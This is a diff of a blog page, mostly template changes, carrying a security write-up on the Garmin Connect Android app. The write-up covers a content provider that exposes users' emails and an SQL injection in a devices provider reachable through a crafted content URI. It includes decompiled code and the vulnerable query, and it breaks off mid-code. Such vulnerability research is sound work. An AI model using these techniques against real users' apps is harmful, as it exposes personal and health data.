@@ -2,110 +2,38 @@
 
 <!DOCTYPE html>
 <html lang="en" itemscope itemtype="http://schema.org/WebPage">
-  <head>
-    
-<script type="text/javascript" >
-    (function(m,e,t,r,i,k,a){m[i]=m[i]||function(){(m[i].a=m[i].a||[]).push(arguments)};
-    m[i].l=1*new Date();k=e.createElement(t),a=e.getElementsByTagName(t)[0],k.async=1,k.src=r,a.parentNode.insertBefore(k,a)})
-    (window, document, "script", "https://mc.yandex.ru/metrika/tag.js", "ym");
- 
-    ym(64685116, "init", {
-         clickmap:true,
-         trackLinks:true,
-         accurateTrackBounce:true
-    });
- </script>
- <noscript><div><img src="https://mc.yandex.ru/watch/64685116" style="position:absolute; left:-9999px;" alt="" /></div></noscript>
- 
+  <head><script>
+      (function() {
+        var saved = localStorage.getItem('theme');
+        var dark = false;
+        if (saved === 'dark') {
+          document.documentElement.setAttribute('data-theme', 'dark');
+          dark = true;
+        } else if (saved === 'light') {
+          document.documentElement.setAttribute('data-theme', 'light');
+        } else if (window.matchMedia('(prefers-color-scheme: dark)').matches) {
+          document.documentElement.setAttribute('data-theme', 'dark');
+          dark = true;
+        }
+        var hljsDark = document.getElementById('hljs-dark');
+        if (hljsDark) {
+          hljsDark.disabled = !dark;
+        }
+      })();
+    </script>
 
   <meta charset="utf-8" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0">
 
-  <title>Инъекция для атлета - (not)Unique experience</title>
+ 
+
+
+  <title>Инъекция для атлета</title>
+
   <meta name="description" content="After yet another workout where my sports watch completely lost GPS, I’d had enough. I decided to dig into its firmware and pinpoint the problem. I couldn’t find it published anywhere. No download section, no public archive, nothing. So, I changed tactics and went in through the Android app instead, hoping I could pull the firmware out from there. That’s where this story really begins.
 
-
-
   
-    
-      
-    
-    
-  
-"><script type="application/ld+json">
-{
-    "@context": "http://schema.org",
-    "@type": "WebSite",
-    "name": "(not)Unique experience",
-    
-    "url": "https:\/\/fi5t.xyz\/"
-}
-</script><script type="application/ld+json">
-{
-  "@context": "http://schema.org",
-  "@type": "Organization",
-  "name": "",
-  "url": "https:\/\/fi5t.xyz\/"
-  
-  
-  
-  
-}
-</script>
-<script type="application/ld+json">
-{
-  "@context": "http://schema.org",
-  "@type": "BreadcrumbList",
-  "itemListElement": [{
-        "@type": "ListItem",
-        "position": 1,
-        "item": {
-          "@id": "https:\/\/fi5t.xyz\/",
-          "name": "home"
-        }
-    },{
-        "@type": "ListItem",
-        "position": 3,
-        "item": {
-          "@id": "https:\/\/fi5t.xyz\/en\/posts\/injection-for-an-athlete\/",
-          "name": "Инъекция для атлета"
-        }
-    }]
-}
-</script><script type="application/ld+json">
-{
-  "@context": "http://schema.org",
-  "@type": "Article",
-  "author": {
-    "name" : "Fi5t"
-  },
-  "headline": "Инъекция для атлета",
-  "description" : "After yet another workout where my sports watch completely lost GPS, I’d had enough. I decided to dig into its firmware and pinpoint the problem. I couldn’t find it published anywhere. No download section, no public archive, nothing. So, I changed tactics and went in through the Android app instead, hoping I could pull the firmware out from there. That’s where this story really begins.\n",
-  "inLanguage" : "en",
-  "wordCount":  2202 ,
-  "datePublished" : "2025-11-14T00:00:00\u002b00:00",
-  "dateModified" : "2025-11-14T00:00:00\u002b00:00",
-  "image" : "https:\/\/fi5t.xyz\/img\/avatar-icon.jpg",
-  "keywords" : [ "" ],
-  "mainEntityOfPage" : "https:\/\/fi5t.xyz\/en\/posts\/injection-for-an-athlete\/",
-  "publisher" : {
-    "@type": "Organization",
-    "name" : "https:\/\/fi5t.xyz\/",
-    "logo" : {
-        "@type" : "ImageObject",
-        "url" : "https:\/\/fi5t.xyz\/img\/avatar-icon.jpg",
-        "height" :  60 ,
-        "width" :  60
-    }
-  }
-}
-</script>
-
-
-<meta property="og:title" content="Инъекция для атлета" />
-<meta property="og:description" content="After yet another workout where my sports watch completely lost GPS, I’d had enough. I decided to dig into its firmware and pinpoint the problem. I couldn’t find it published anywhere. No download section, no public archive, nothing. So, I changed tactics and went in through the Android app instead, hoping I could pull the firmware out from there. That’s where this story really begins.
-
 
 
   
@@ -115,75 +43,214 @@
     
   
 ">
-<meta property="og:image" content="https://fi5t.xyz/img/avatar-icon.jpg" />
-<meta property="og:url" content="https://fi5t.xyz/en/posts/injection-for-an-athlete/" />
-<meta property="og:type" content="website" />
-<meta property="og:site_name" content="(not)Unique experience" />
+  <meta name="author" content="Fi5t"/><script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@id": "https://fi5t.xyz/#website",
+  "@type": "WebSite",
+  "name": "(not)Unique experience",
+  "url": "https://fi5t.xyz/"
+}
+</script>
+<script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@id": "https://fi5t.xyz/#organization",
+  "@type": "Organization",
+  "name": "Fi5t",
+  "url": "https://fi5t.xyz/"
+}
+</script>
+<script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@id": "https://fi5t.xyz/en/posts/injection-for-an-athlete/",
+  "@type": "WebPage",
+  "breadcrumb": {
+    "@id": "https://fi5t.xyz/en/posts/injection-for-an-athlete/#breadcrumb"
+  },
+  "name": "Инъекция для атлета",
+  "url": "https://fi5t.xyz/en/posts/injection-for-an-athlete/"
+}
+</script>
+<script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@id": "https://fi5t.xyz/en/posts/injection-for-an-athlete/#breadcrumb",
+  "@type": "BreadcrumbList",
+  "itemListElement": [
+    {
+      "@type": "ListItem",
+      "item": "https://fi5t.xyz/",
+      "name": "Home",
+      "position": 1
+    },
+    {
+      "@type": "ListItem",
+      "item": "https://fi5t.xyz/en/posts/",
+      "name": "Posts",
+      "position": 2
+    },
+    {
+      "@type": "ListItem",
+      "item": "https://fi5t.xyz/en/posts/injection-for-an-athlete/",
+      "name": "Инъекция для атлета",
+      "position": 3
+    }
+  ]
+}
+</script>
+<script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@id": "https://fi5t.xyz/en/posts/injection-for-an-athlete/#article",
+  "@type": "Article",
+  "author": {
+    "@id": "https://fi5t.xyz/#author",
+    "@type": "Person",
+    "name": "Fi5t",
+    "url": "https://fi5t.xyz/"
+  },
+  "dateCreated": "2025-11-14T00:00:00+00:00",
+  "dateModified": "2025-11-14T00:00:00+00:00",
+  "datePublished": "2025-11-14T00:00:00+00:00",
+  "description": "After yet another workout where my sports watch completely lost GPS, I’d had enough. I decided to dig into its firmware and pinpoint the problem. I couldn’t find it published anywhere. No download section, no public archive, nothing. So, I changed tactics and went in through the Android app instead, hoping I could pull the firmware out from there. That’s where this story really begins.\n",
+  "headline": "Инъекция для атлета",
+  "image": "https://fi5t.xyz/img/avatar-icon.jpg",
+  "inLanguage": "en",
+  "isPartOf": {
+    "@id": "https://fi5t.xyz/en/posts/injection-for-an-athlete/"
+  },
+  "keywords": [],
+  "mainEntityOfPage": {
+    "@id": "https://fi5t.xyz/en/posts/injection-for-an-athlete/"
+  },
+  "publisher": {
+    "@type": "Organization",
+    "logo": {
+      "@type": "ImageObject",
+      "height": 60,
+      "url": "https://fi5t.xyz/img/avatar-icon.jpg",
+      "width": 60
+    },
+    "name": "(not)Unique experience"
+  },
+  "timeRequired": "PT11M",
+  "wordCount": 2202
+}
+</script>
 
+
+<meta property="og:url" content="https://fi5t.xyz/en/posts/injection-for-an-athlete/">
+	<meta property="og:site_name" content="(not)Unique experience">
+	<meta property="og:title" content="Инъекция для атлета">
+	<meta property="og:description" content="After yet another workout where my sports watch completely lost GPS, I’d had enough. I decided to dig into its firmware and pinpoint the problem. I couldn’t find it published anywhere. No download section, no public archive, nothing. So, I changed tactics and went in through the Android app instead, hoping I could pull the firmware out from there. That’s where this story really begins.">
+	<meta property="og:locale" content="en">
+	<meta property="og:type" content="article">
+		<meta property="article:section" content="posts">
+		<meta property="article:published_time" content="2025-11-14T00:00:00+00:00">
+		<meta property="article:modified_time" content="2025-11-14T00:00:00+00:00">
+
+<link rel="canonical" href="https://fi5t.xyz/en/posts/injection-for-an-athlete/" />
   <meta name="twitter:title" content="Инъекция для атлета" />
   <meta name="twitter:description" content="After yet another workout where my sports watch completely lost GPS, I’d had enough. I decided to dig into its firmware and pinpoint the problem. I couldn’t find it published anywhere. No download …">
   <meta name="twitter:image" content="https://fi5t.xyz/img/avatar-icon.jpg" />
   <meta name="twitter:card" content="summary_large_image" />
-  <link href='https://fi5t.xyz/img/favicon.ico' rel='icon' type='image/x-icon'/>
-  <meta name="generator" content="Hugo 0.152.2">
-  <link rel="alternate" href="https://fi5t.xyz/en/index.xml" type="application/rss+xml" title="(not)Unique experience"><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/KaTeX/0.10.0/katex.min.css" integrity="sha384-9eLZqc9ds8eNjO3TmqPeYcDj8n+Qfa4nuSiGYa6DjLNcv9BtN69ZIulL9+8CqC9Y" crossorigin="anonymous">
-  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v5.5.0/css/all.css" integrity="sha384-B4dIYHKNBt8Bc12p+WXckhzcICo0wtJAoU8YZTY5qE0Id1GSseTk6S+L3BlXeVIU" crossorigin="anonymous">
-  <link rel="stylesheet" href="https://maxcdn.bootstrapcdn.com/bootstrap/3.3.7/css/bootstrap.min.css" integrity="sha384-BVYiiSIFeK1dGmJRAkycuHAHRg32OmUcww7on3RYdg4Va+PmSTsz/K68vbdEjh4u" crossorigin="anonymous"><link rel="stylesheet" href="https://fi5t.xyz/css/main.css" />
-  <link rel="stylesheet" href="https://fi5t.xyz/css/custom.css" /><link rel="stylesheet" href="https://fonts.googleapis.com/css?family=Lora:400,700,400italic,700italic" />
-  <link rel="stylesheet" href="https://fonts.googleapis.com/css?family=Open+Sans:300italic,400italic,600italic,700italic,800italic,400,300,600,700,800" /><link rel="stylesheet" href="https://fi5t.xyz/css/syntax.css" /><link rel="stylesheet" href="https://fi5t.xyz/css/codeblock.css" /><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/photoswipe/4.1.2/photoswipe.min.css" integrity="sha384-h/L2W9KefUClHWaty3SLE5F/qvc4djlyR4qY3NUV5HGQBBW7stbcfff1+I/vmsHh" crossorigin="anonymous">
-  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/photoswipe/4.1.2/default-skin/default-skin.min.css" integrity="sha384-iD0dNku6PYSIQLyfTOpB06F2KCZJAKLOThS5HRe8b3ibhdEQ6eKsFf/EeFxdOt5R" crossorigin="anonymous">
+
+  <link href='/img/favicon.ico' rel='icon' type='image/x-icon'/>
+<meta name="generator" content="Hugo 0.162.1">
+<link rel="alternate" href="https://fi5t.xyz/en/index.xml" type="application/rss+xml" title="(not)Unique experience">
 
 
+    <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/katex@0.16.45/dist/katex.min.css" integrity="sha384-UA8juhPf75SzzAMA/4fo3yOU7sBJ0om7SCD2GHq0fZqZco6tr1UCV7nUbk9J90JM" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v7.2.0/css/brands.css" integrity="sha384-+PvcAGLOWIanfjuRoscHUyZB100N7wP779T8D3ao0FniyFFKMw9MIJpgtJO3+pdF" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v7.2.0/css/fontawesome.css" integrity="sha384-mj4mLShEAyWi4Bui9LmFkAjPYWof6WrG8DfS8ebHhjm4/MClMqMMHpQzehNk5HeM" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v7.2.0/css/regular.css" integrity="sha384-eS8Ja07iO8AOH11Hzegc5aZyN8CpY+oFwClH6MIlOKUOA3J4Oqjt8Xia9VUSU0GB" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v7.2.0/css/solid.css" integrity="sha384-LpGibDKKReBRP3epUOaN9WBgkrQ1pJIvrrTugkYxVQgDvYuMCRaXk6YkrZ/h3aWk" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v7.2.0/css/svg.css" integrity="sha384-V18zH+yIEosaHAByV0h4dqHHMPzBxZ7CYz9GQ1YsLTE9QIkEme0jAw9Qir7aIFT+" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v7.2.0/css/svg-with-js.css" integrity="sha384-K25UPiwKhSAcEPQskU+UjXpz4iScCTNX5tcEpAGp1hQFNkOoIIwZiV69SfEfaRjK" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v7.2.0/css/v4-font-face.css" integrity="sha384-YFnAdl87B7pW+Vhp7w9pvA8ZdBL8DQni4/++wrZ0f7o/Sc0pyThczmxZk9xLyc0Z" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v7.2.0/css/v4-shims.css" integrity="sha384-FnTDI00psVcN3KkfAip/6yRCeN17N3R7HZoAj+2+nttp8n1/vHfYUWvlscoUUhGJ" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v7.2.0/css/v5-font-face.css" integrity="sha384-FUMXkSpZU/e6Ua2owr0Mktp/gtxxiK1OgCS1vDr8Lsz+gbyDFMSiKeHBRa07EjDn" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.8/dist/css/bootstrap.min.css" integrity="sha384-sRIl4kxILFvY47J16cr9ZwB07vP4J8+LH7qKQnuqkuIAvNWLzeN8tE5YBujZqJLB" crossorigin="anonymous">
+
+  <link rel="stylesheet" href="/css/main.css" />
+  <link rel="stylesheet" href="/css/print.css" media="print" /><link rel="stylesheet" href="/css/dark.css" /><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Lora:ital,wght@0,400;0,700;1,400;1,700&display=swap" />
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Open+Sans:ital,wght@0,400;0,600;0,700;1,400;1,600;1,700&display=swap" /><link rel="stylesheet" href="/css/syntax.css" /><link id="hljs-dark" rel="stylesheet" href="/css/syntax-dark.css" /><link rel="stylesheet" href="/css/codeblock.css" /><link rel="stylesheet" href="/css/toc.css" /><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/photoswipe@5.4.4/dist/photoswipe.css" integrity="sha384-IfxC36XL/toUyJ939C73PcgMuRzAZuIzZxE38drsmO5p6jD7ei+Zx/1oA/0l8ysE" crossorigin="anonymous">
 
   </head>
   <body>
-    <nav class="navbar navbar-default navbar-fixed-top navbar-custom">
+    <nav class="navbar navbar-expand-md navbar-light navbar-custom fixed-top">
   <div class="container-fluid">
-    <div class="navbar-header">
-      <button type="button" class="navbar-toggle" data-toggle="collapse" data-target="#main-navbar">
-        <span class="sr-only">Toggle navigation</span>
-        <span class="icon-bar"></span>
-        <span class="icon-bar"></span>
-        <span class="icon-bar"></span>
+    <a class="navbar-brand" href="https://fi5t.xyz/en/">(not)Unique experience</a>
+    <div class="d-flex align-items-center">
+      
+      
+      
+      
+      
+      
+      <button class="theme-toggle" id="toc-toggle" aria-label="Table of contents" data-bs-toggle="tooltip" data-bs-placement="bottom" title="Table of contents">
+        <span class="fas fa-list"></span>
       </button>
-      <a class="navbar-brand" href="https://fi5t.xyz/en/">(not)Unique experience</a>
+      
+      
+      
+      <button class="theme-toggle" id="theme-toggle" aria-label="Theme" data-bs-toggle="tooltip" data-bs-placement="bottom" data-tooltip-auto="Auto (follows system)" data-tooltip-light="Light mode" data-tooltip-dark="Dark mode" title="Auto (follows system)">
+        <span class="fas fa-adjust" id="theme-icon-auto"></span>
+        <span class="fas fa-sun" id="theme-icon-light" style="display: none;"></span>
+        <span class="fas fa-moon" id="theme-icon-dark" style="display: none;"></span>
+      </button>
+      
+      
+      <button type="button" class="navbar-toggler" data-bs-toggle="collapse" data-bs-target="#main-navbar" aria-controls="main-navbar" aria-expanded="false" aria-label="Toggle navigation">
+        <span class="navbar-toggler-icon"></span>
+      </button>
     </div>
 
     <div class="collapse navbar-collapse" id="main-navbar">
-      <ul class="nav navbar-nav navbar-right">
+      <ul class="navbar-nav ms-auto">
         
           
-            <li>
-              <a title="Tags" href="/en/tags">Tags</a>
+          
+          
+            <li class="nav-item" >
+              <a class="nav-link" title="Tags" href="/en/tags">Tags</a>
             </li>
           
         
 
-        
           
-            <li>
+            
+            
+            
+            
               
-                
-                  <a href="https://fi5t.xyz/posts/injection-for-an-athlete/">ru</a>
-                
+                <li class="nav-item" >
+                  <a class="nav-link" href="https://fi5t.xyz/posts/injection-for-an-athlete/">ru</a>
+                </li>
               
-            </li>
+            
           
         
 
         
       </ul>
+      
+
     </div>
 
     
-      <div class="avatar-container">
-        <div class="avatar-img-border">
-          <a title="(not)Unique experience" href="https://fi5t.xyz/en/">
-            <img class="avatar-img" src="https://fi5t.xyz/img/avatar-icon.jpg" alt="(not)Unique experience" />
-           
-          </a>
+    
+      
+        <div class="avatar-container">
+          <div class="avatar-img-border">
+            <a title="(not)Unique experience" href="https://fi5t.xyz/en/">
+              <img class="avatar-img" src="/img/avatar-icon.jpg" alt="(not)Unique experience" />
+             
+            </a>
+          </div>
         </div>
-      </div>
+      
     
 
   </div>
@@ -192,103 +259,86 @@
 
 
 
+
+
+
+
     
 
 
-<div class="pswp" tabindex="-1" role="dialog" aria-hidden="true">
-
-<div class="pswp__bg"></div>
-
-<div class="pswp__scroll-wrap">
-    
-    <div class="pswp__container">
-      <div class="pswp__item"></div>
-      <div class="pswp__item"></div>
-      <div class="pswp__item"></div>
-    </div>
-    
-    <div class="pswp__ui pswp__ui--hidden">
-    <div class="pswp__top-bar">
-      
-      <div class="pswp__counter"></div>
-      <button class="pswp__button pswp__button--close" title="Close (Esc)"></button>
-      <button class="pswp__button pswp__button--share" title="Share"></button>
-      <button class="pswp__button pswp__button--fs" title="Toggle fullscreen"></button>
-      <button class="pswp__button pswp__button--zoom" title="Zoom in/out"></button>
-      
-      
-      <div class="pswp__preloader">
-        <div class="pswp__preloader__icn">
-          <div class="pswp__preloader__cut">
-            <div class="pswp__preloader__donut"></div>
-          </div>
-        </div>
-      </div>
-    </div>
-    <div class="pswp__share-modal pswp__share-modal--hidden pswp__single-tap">
-      <div class="pswp__share-tooltip"></div>
-    </div>
-    <button class="pswp__button pswp__button--arrow--left" title="Previous (arrow left)">
-    </button>
-    <button class="pswp__button pswp__button--arrow--right" title="Next (arrow right)">
-    </button>
-    <div class="pswp__caption">
-      <div class="pswp__caption__center"></div>
-    </div>
-    </div>
-    </div>
-</div>
 
 
-
-
-
-
-
-
-
-
-
-
-
-<header class="header-section ">
   
-  <div class="intro-header no-img">
-    <div class="container">
-      <div class="row">
-        <div class="col-lg-8 col-lg-offset-2 col-md-10 col-md-offset-1">
-          <div class="posts-heading">
-            
-            <h1>Инъекция для атлета</h1>
-            
-            
-            <hr class="small">
-            
-            
-            
+
+  <header class="header-section ">
+    
+    
+    <div class="intro-header no-img">
+      <div class="container">
+        <div class="row">
+          <div class="col-md-10 offset-md-1">
+            <div class="posts-heading">
+              
+              
+                <h1>Инъекция для атлета</h1>
+              
+              
+              
+              
+
+
+              
+                <span class="post-meta">
+  
+  
+  
+  
+  <i class="fas fa-calendar"></i>&nbsp;Posted on November 14, 2025
+  
+  
+    &nbsp;|&nbsp;<i class="fas fa-clock"></i>&nbsp;11&nbsp;min
+  
+  
+    &nbsp;|&nbsp;<i class="fas fa-book"></i>&nbsp;2202&nbsp;words
+  
+  &nbsp;|&nbsp;<i class="fas fa-user"></i>&nbsp;Fi5t
+  &nbsp;&bull;&nbsp;Other languages: <a href="https://fi5t.xyz/posts/injection-for-an-athlete/" lang="ru">ru</a>
+</span>
+
+              
+            </div>
           </div>
         </div>
       </div>
     </div>
-  </div>
-</header>
+  
+    
+
+  </header>
+
 
     
-<div class="container" role="main">
-  <div class="row">
-    <div class="col-lg-8 col-lg-offset-2 col-md-10 col-md-offset-1">
-      <article role="main" class="blog-post">
-        <p>After yet another workout where my sports watch completely lost GPS, I’d had enough. I decided to dig into its firmware and pinpoint the problem. I couldn’t find it published anywhere. No download section, no public archive, nothing. So, I changed tactics and went in through the Android app instead, hoping I could pull the firmware out from there. That’s where this story really begins.</p>
+  <div class="container" role="main">
+    <div class="row">
+      <div class="col-md-10 offset-md-1">
+        <article role="main" class="blog-post">
+          
 
-<link rel="stylesheet" href="https://fi5t.xyz/css/hugo-easy-gallery.css" />
-<div class="box" >
-  <figure  itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
+          
+
+          <p>After yet another workout where my sports watch completely lost GPS, I’d had enough. I decided to dig into its firmware and pinpoint the problem. I couldn’t find it published anywhere. No download section, no public archive, nothing. So, I changed tactics and went in through the Android app instead, hoping I could pull the firmware out from there. That’s where this story really begins.</p>
+
+  
+<link rel="stylesheet" href="/css/hugo-easy-gallery.css" />
+<div class="box fancy-figure caption-position-bottom" >
+  <figure itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
     <div class="img">
       <img itemprop="thumbnail" src="/img/injection-for-an-athlete/kdpv.png" alt="/img/injection-for-an-athlete/kdpv.png"/>
     </div>
-    <a href="/img/injection-for-an-athlete/kdpv.png" itemprop="contentUrl"></a>
+    <a href="/img/injection-for-an-athlete/kdpv.png" itemprop="contentUrl" target="_blank"></a>
   </figure>
 </div>
+
 
 <p>I started by looking at the app’s manifest. Maybe there would be something useful hiding in plain sight. There was. I didn’t have to look for long before I found something interesting.</p>
 <div class="highlight"><pre tabindex="0" class="chroma"><code class="language-xml" data-lang="xml"><span class="line"><span class="cl"><span class="nt">&lt;provider</span>
@@ -334,18 +384,20 @@
 </span></span></span><span class="line"><span class="cl"><span class="w">	        </span><span class="k">return</span><span class="w"> </span><span class="kc">null</span><span class="p">;</span><span class="w">
 </span></span></span><span class="line"><span class="cl"><span class="w">	    </span><span class="p">}</span><span class="w">
 </span></span></span><span class="line"><span class="cl"><span class="w">	</span><span class="p">}</span><span class="w">
-</span></span></span><span class="line"><span class="cl"><span class="w"></span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="p">}</span><span class="w">
 </span></span></span></code></pre></div><p>From the decompiled provider code, it was clear that retrieving user data requires calling the <code>getSignedInUserInfo</code> method. There are no additional restrictions. Any application can request this data. I used adb to check whether the provider actually exposes the data it claims, or if the fields are outdated and empty. After signing in to the app, I invoked <code>getSignedInUserInfo</code>.</p>
 
+  
 
-<div class="box" >
-  <figure  itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
+<div class="box fancy-figure caption-position-bottom" >
+  <figure itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
     <div class="img">
       <img itemprop="thumbnail" src="/img/injection-for-an-athlete/ssoprovider.png" alt="/img/injection-for-an-athlete/ssoprovider.png"/>
     </div>
-    <a href="/img/injection-for-an-athlete/ssoprovider.png" itemprop="contentUrl"></a>
+    <a href="/img/injection-for-an-athlete/ssoprovider.png" itemprop="contentUrl" target="_blank"></a>
   </figure>
 </div>
+
 
 <p>It looked promising and at first glance it seemed like it could enable an account takeover, but it does not. The extracted data is not enough to get the user’s authorization token. In addition to the <code>userToken/userSecret</code> pair, you also need a second pair, <code>consumerToken/consumerSecret</code>. Those can only be obtained by registering for Garmin’s developer program. I couldn’t confirm this theory because enrollment in the program requires Garmin to verify you. So in practice, the most you can pull from this vulnerability is the authorized user’s email address and profile ID.</p>
 <h2 id="devicesprovider">DevicesProvider</h2>
@@ -420,35 +472,39 @@
 </span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="k">return</span><span class="w"> </span><span class="n">m10126a</span><span class="p">(</span><span class="n">C1046i9</span><span class="p">.</span><span class="na">m2940s</span><span class="p">(</span><span class="n">arrayList3</span><span class="p">),</span><span class="w"> </span><span class="n">z7</span><span class="p">);</span><span class="w">
 </span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="p">}</span><span class="w">
 </span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="p">...</span><span class="w">
-</span></span></span><span class="line"><span class="cl"><span class="w"></span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="p">}</span><span class="w">
 </span></span></span></code></pre></div><p>I’ve trimmed and simplified the decompiled provider code so it’s easier to follow. The provider checks the supplied URI against a predefined pattern and, if it matches, calls the <code>query</code> method. That method then decides whether the request is for all data at once or for a specific identifier. There is also an interesting feature where you can pass multiple identifiers separated by commas. This input ends up shaping the final SQL query that goes to the database. If you look closely at how that query is built, the problem becomes obvious. The query is assembled with <code>StringBuilder</code> and there is no sanitization, which means an SQL injection is possible.</p>
 <p>In general, SQL injections in providers are not rare. They are <a href="https://blog.ostorlab.co/android-sql-contentProvider-sql-injections.html">found</a> even in system providers, and Google does not plan to fix them. Why is that? The answer is simple. In most cases the provider is backed by a database with a single table (plus service tables), or the remaining tables are just supporting tables that no one cares about. Consequently, if you can pull data from the provider and that data is useful, that alone is enough to confirm the vulnerability.</p>
 <p>I got lucky in this case. The injection turned out to be genuinely useful, because the database behind the provider included several valuable tables.
 
+  
 
-<div class="box" >
-  <figure  itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
+<div class="box fancy-figure caption-position-bottom" >
+  <figure itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
     <div class="img">
       <img itemprop="thumbnail" src="/img/injection-for-an-athlete/database.png" alt="/img/injection-for-an-athlete/database.png"/>
     </div>
-    <a href="/img/injection-for-an-athlete/database.png" itemprop="contentUrl"></a>
+    <a href="/img/injection-for-an-athlete/database.png" itemprop="contentUrl" target="_blank"></a>
   </figure>
 </div>
+
 
 For example, the <code>json</code> table holds detailed information about user parameters, including data that could be considered medical. At this point I had everything I needed for an attack, so I could start working on an actual exploit.</p>
 <h2 id="exploitation-of-a-vulnerability">Exploitation of a vulnerability</h2>
 <p>To reach a URI that is vulnerable to injection, you first need the device identifier. Getting it is straightforward. You can simply run a basic request to list all devices.
 For clarity, I’ll show all the intermediate requests using <code>adb</code>.
 
+  
 
-<div class="box" >
-  <figure  itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
+<div class="box fancy-figure caption-position-bottom" >
+  <figure itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
     <div class="img">
       <img itemprop="thumbnail" src="/img/injection-for-an-athlete/query.png" alt="/img/injection-for-an-athlete/query.png"/>
     </div>
-    <a href="/img/injection-for-an-athlete/query.png" itemprop="contentUrl"></a>
+    <a href="/img/injection-for-an-athlete/query.png" itemprop="contentUrl" target="_blank"></a>
   </figure>
 </div>
+
 </p>
 <p>Using this query, you extract the first useful piece of information, which is the product number. A user may have multiple devices connected, but that does not affect the exploitation chain. Everything that follows can be applied to any connected device. With the device number in hand, you can send a request to the URI <code>content://com.garmin.android.apps.connectmobile.contentprovider.devices/devices/product_nbrs/2158</code>, which should return the same information shown in the previous screenshot. It is important to understand that the following query will be executed against the database:</p>
 <div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sql" data-lang="sql"><span class="line"><span class="cl"><span class="k">SELECT</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">devices</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">product_nbr</span><span class="o">=</span><span class="s1">&#39;2158&#39;</span><span class="w"> </span><span class="k">ORDER</span><span class="w"> </span><span class="k">BY</span><span class="w"> </span><span class="n">is_connected</span><span class="w"> </span><span class="k">desc</span><span class="p">,</span><span class="w"> </span><span class="n">last_connected_timestamp</span><span class="w"> </span><span class="k">desc</span><span class="w">
@@ -456,12 +512,12 @@ For clarity, I’ll show all the intermediate requests using <code>adb</code>.
 <p>That was not the only problem I ran into while exploiting this vulnerability. There was one critical requirement: the query had to avoid commas entirely. This restriction is enforced by the following code from the provider:</p>
 <div class="highlight"><pre tabindex="0" class="chroma"><code class="language-java" data-lang="java"><span class="line"><span class="cl"><span class="n">String</span><span class="o">[]</span><span class="w"> </span><span class="n">strArrSplit</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">uri</span><span class="p">.</span><span class="na">getLastPathSegment</span><span class="p">().</span><span class="na">split</span><span class="p">(</span><span class="s">&#34;,&#34;</span><span class="p">);</span><span class="w">
 </span></span></span><span class="line"><span class="cl"><span class="w">
-</span></span></span><span class="line"><span class="cl"><span class="w"></span><span class="n">StringBuilder</span><span class="w"> </span><span class="n">sb2</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">StringBuilder</span><span class="p">(</span><span class="s">&#34;product_nbr&#34;</span><span class="p">);</span><span class="w">
-</span></span></span><span class="line"><span class="cl"><span class="w"></span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">strArrSplit</span><span class="p">.</span><span class="na">length</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">1</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="n">StringBuilder</span><span class="w"> </span><span class="n">sb2</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">StringBuilder</span><span class="p">(</span><span class="s">&#34;product_nbr&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">strArrSplit</span><span class="p">.</span><span class="na">length</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">1</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w">
